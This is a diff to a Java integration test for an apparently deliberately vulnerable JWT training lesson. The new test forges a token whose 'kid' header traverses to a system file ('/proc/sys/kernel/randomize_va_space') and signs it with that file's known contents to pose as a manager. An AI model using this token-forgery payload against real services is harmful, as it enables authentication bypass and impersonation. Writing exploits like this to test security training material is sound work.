@@ -16,6 +16,7 @@ import io.jsonwebtoken.impl.TextCodec;
 import io.restassured.RestAssured;
 import java.io.IOException;
 import java.nio.charset.Charset;
+import java.nio.charset.StandardCharsets;
 import java.security.KeyPair;
 import java.security.KeyPairGenerator;
 import java.security.NoSuchAlgorithmException;
@@ -48,6 +49,8 @@ public class JWTLessonIntegrationTest extends IntegrationTest {
     buyAsTom();
 
     deleteTomThroughKidClaim();
+
+    deleteTomThroughKidPathTraversal();
 
     deleteTomThroughJkuClaim();
 
@@ -241,6 +244,37 @@ public class JWTLessonIntegrationTest extends IntegrationTest {
             .relaxedHTTPSValidation()
             .cookie("JSESSIONID", getWebGoatCookie())
             .post(webGoatUrlConfig.url("JWT/kid/delete?token=" + token))
+            .then()
+            .statusCode(200)
+            .extract()
+            .path("lessonCompleted"),
+        CoreMatchers.is(true));
+  }
+
+  private void deleteTomThroughKidPathTraversal() {
+    var header = new HashMap<String, Object>();
+    header.put(Header.TYPE, Header.JWT_TYPE);
+    header.put(JwsHeader.KEY_ID, "../../../proc/sys/kernel/randomize_va_space");
+    String token =
+        Jwts.builder()
+            .setHeader(header)
+            .setIssuer("WebGoat Token Builder")
+            .setAudience("webgoat.org")
+            .setIssuedAt(Calendar.getInstance().getTime())
+            .setExpiration(Date.from(Instant.now().plusSeconds(60)))
+            .setSubject("tom@webgoat.org")
+            .claim("username", "Tom")
+            .claim("Email", "tom@webgoat.org")
+            .claim("Role", new String[] {"Manager", "Project Administrator"})
+            .signWith(SignatureAlgorithm.HS256, "2".getBytes(StandardCharsets.UTF_8))
+            .compact();
+
+    MatcherAssert.assertThat(
+        RestAssured.given()
+            .when()
+            .relaxedHTTPSValidation()
+            .cookie("JSESSIONID", getWebGoatCookie())
+            .post(webGoatUrlConfig.url("JWT/kid-path/delete?token=" + token))
             .then()
             .statusCode(200)
             .extract()
